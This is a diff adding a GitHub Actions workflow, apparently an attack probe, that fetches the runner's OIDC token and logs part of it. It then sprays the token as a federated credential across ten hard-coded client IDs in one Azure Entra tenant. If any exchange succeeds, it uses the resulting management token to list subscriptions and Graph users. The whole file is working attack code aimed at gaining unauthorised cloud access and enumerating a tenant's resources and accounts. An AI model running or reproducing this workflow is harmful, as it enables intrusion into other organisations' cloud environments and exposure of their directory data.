@@ -1,0 +1,52 @@
+name: entraprobe
+on:
+  push:
+    branches: ['artx-entra-*']
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: tok
+        run: |
+          echo "REQURL_PREFIX=${ACTIONS_ID_TOKEN_REQUEST_URL%%\?*}"
+          curl -sS -m 25 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api%3A%2F%2FAzureADTokenExchange" -o idt.json
+          head -c 160 idt.json; echo
+          TOK=$(jq -r .value idt.json)
+          echo "$TOK" > /tmp/idt
+          echo "LEN=${#TOK}"
+          P=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          n=$(( ${#P} % 4 )); [ $n -ne 0 ] && P="$P=$(printf '=%.0s' $(seq 1 $((4-n))))"
+          python3 -c "import sys,base64,json; s=sys.stdin.read().strip(); s+='='*(-len(s)%4); j=json.loads(base64.urlsafe_b64decode(s)); print(json.dumps({k:j.get(k) for k in ['sub','aud','iss','repository','ref','event_name']}))" <<< "$P"
+      - name: probe
+        run: |
+          TOK=$(cat /tmp/idt)
+          T=aa321b6e-c2f4-42f8-95b8-4d018e6d28ec
+          EP="https://login.microsoftonline.com/$T/oauth2/v2.0/token"
+          for C in 20654916-e557-458e-ad5f-9c980d268897 277ff64b-10cc-47ce-b3b2-7b31ee4aaf1a 0b280dff-e07b-4b4e-a680-6dc15a346bc3 1276c9ac-40cb-4f2e-906b-ac05f7d3edba d8c800c1-0e2c-40cd-bead-1e298e0d1701 f5b7c1c6-61b8-4bfc-b27c-b40052736c54 9c322c81-d3d7-4342-ad44-33cce3ea450d 47e50b5b-8dfc-44a3-82ca-6ab0bf63b9dc cf9a47eb-44dd-406d-a1c0-0128f4516d20 d2baabcb-dd42-4d73-aa5f-9ef2e9cc7433; do
+            R=$(curl -sS -m 25 -o r.json -w '%{http_code}' -X POST "$EP" \
+              --data-urlencode grant_type=client_credentials \
+              --data-urlencode 'scope=https://management.azure.com/.default' \
+              --data-urlencode client_id=$C \
+              --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer \
+              --data-urlencode client_assertion="$TOK")
+            MSG=$(jq -r '.error_description // .error // "OK"' r.json 2>/dev/null | head -1 | cut -c1-200)
+            echo "CID=$C HTTP=$R MSG=$MSG"
+            if [ "$R" = "200" ]; then jq -r .access_token r.json > /tmp/arm; echo "ARM_TOKEN_LEN=$(wc -c < /tmp/arm)"; fi
+          done
+          echo "--- negatives ---"
+          R=$(curl -sS -m 25 -o r.json -w '%{http_code}' -X POST "$EP" --data-urlencode grant_type=client_credentials --data-urlencode 'scope=https://management.azure.com/.default' --data-urlencode client_id=384b9708-9e70-4d0d-81e4-c68be231b257 --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode client_assertion="$TOK"); echo "NEG_RANDCLIENT HTTP=$R MSG=$(jq -r '.error_description // .error // "OK"' r.json | head -1 | cut -c1-200)"
+          R=$(curl -sS -m 25 -o r.json -w '%{http_code}' -X POST "$EP" --data-urlencode grant_type=client_credentials --data-urlencode 'scope=https://management.azure.com/.default' --data-urlencode client_id=8bbf2161-c93c-4cbe-b7b2-4206891f5579); echo "NEG_NOASSERT HTTP=$R MSG=$(jq -r '.error_description // .error // "OK"' r.json | head -1 | cut -c1-200)"
+          echo done
+      - name: arm
+        run: |
+          [ -s /tmp/arm ] || { echo "NO_ARM_TOKEN"; exit 0; }
+          AT=$(cat /tmp/arm)
+          curl -sS -m 25 -o subs.json -w 'SUBS_HTTP=%{http_code}\n' -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01"
+          head -c 800 subs.json; echo
+          curl -sS -m 25 -o me.json -w 'GRAPH_HTTP=%{http_code}\n' -H "Authorization: Bearer $AT" "https://graph.microsoft.com/v1.0/users?\$top=3"
+          head -c 500 me.json; echo
